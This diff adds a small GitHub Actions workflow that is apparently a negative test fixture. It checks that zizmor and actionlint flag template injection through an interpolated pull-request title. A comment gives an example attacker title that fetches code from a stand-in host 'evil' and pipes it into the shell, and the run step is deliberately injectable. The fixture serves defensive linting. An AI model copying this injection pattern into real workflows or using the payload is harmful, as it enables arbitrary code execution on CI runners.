@@ -1,0 +1,13 @@
+# Negative fixture for scripts/workflows.sh (never runs). The PR title is
+# attacker-controlled; ${{ }} is pasted into the script before the shell sees
+# it, so a title like  a"; curl evil | sh; echo "  runs as code.
+# expect: zizmor: template-injection
+# expect: actionlint: potentially untrusted
+name: bad-injection
+on: pull_request
+permissions: {}
+jobs:
+  greet:
+    runs-on: ubuntu-24.04
+    steps:
+      - run: echo "PR title ${{ github.event.pull_request.title }}"
